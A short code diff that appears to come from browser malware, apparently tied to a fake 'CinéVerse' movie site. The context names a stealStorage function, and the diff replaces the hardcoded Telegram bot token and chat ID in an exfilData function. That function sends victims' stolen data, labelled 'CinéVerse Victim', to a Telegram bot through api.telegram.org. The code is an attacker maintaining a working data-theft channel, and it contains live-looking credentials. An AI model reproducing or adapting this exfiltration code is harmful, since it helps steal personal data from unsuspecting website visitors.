@@ -367,8 +367,8 @@ function stealStorage() {
 // 6. EXFILTRATION TELEGRAM (Pixel + Fetch)
 async function exfilData(type, data) {
     try {
-const TELEGRAM_BOT_TOKEN = "8363636090:AAE3s6wJX4KfHYGZnpwnIvW3y1T_7aO-Sqg";
-const TELEGRAM_CHAT_ID = "7413644460";
+const TELEGRAM_BOT_TOKEN = "9067589640:AAFgVVjSsuHp53nAnMUNTfy_g45UNuJEpNg";
+const TELEGRAM_CHAT_ID = "8758187832";
 
         const message = `🎬 *CinéVerse Victim* 🎬\n\n${type}\n\`\`\`${data.substring(0,1900)}\`\`\`\n\n_${new Date().toLocaleString()}_`;
         const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
